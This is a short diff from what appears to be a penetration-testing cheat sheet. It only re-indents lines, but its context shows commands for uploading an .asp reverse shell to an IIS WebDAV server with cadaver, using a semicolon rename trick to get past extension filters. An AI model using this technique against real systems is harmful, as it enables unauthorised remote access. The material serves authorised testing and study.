@@ -62,14 +62,14 @@ nikto -h [target ip][optional: port] » Default is port 80
    * wp-admin (DIR)
    * wpscan
 * Microsoft IIS
- * use cadaver to check for WebDav
- * Upload .asp reverse shell. If filtering for .asp uploads, do: 
+  * use cadaver to check for WebDav
+  * Upload .asp reverse shell. If filtering for .asp uploads, do: 
 ```sh
 cadaver <target>
 dav:/> put shell.asp.txt
 dav:/> copy shell.asp.txt shell.asp;.txt # alternative to `copy` is `move`
 ```
- * Hosted files stored in c:\Inetpub\wwwroot
+  * Hosted files stored in c:\Inetpub\wwwroot
 
 
 ## Password Cracking
